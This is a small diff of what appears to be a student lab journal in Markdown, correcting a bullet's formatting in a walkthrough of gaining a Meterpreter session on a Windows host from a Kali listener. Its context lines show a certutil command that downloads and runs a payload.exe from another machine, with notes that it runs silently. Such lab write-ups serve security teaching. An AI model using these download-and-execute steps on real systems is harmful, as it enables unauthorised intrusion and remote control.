@@ -345,7 +345,7 @@ certutil -urlcache -f http://10.0.17.25:8000/payload.exe payload.exe
 C:\temp\payload.exe
 ```
 * It'll look like nothing happened that's correct, it runs silently. Flip back to my Kali listener terminal and within a few seconds I should see:
-*** Tech Journal Submission 1: (screenshot of the Meterpreter session established):**
+* **Tech Journal Submission 1: (screenshot of the Meterpreter session established):**
 <img width="699" height="326" alt="image" src="https://github.com/user-attachments/assets/0e5cf5d7-df48-4633-8cc8-324f00f7bb51" />
 
 8. In a `meterpreter >` prompt. To confirm I'm really on the Windows box, run:
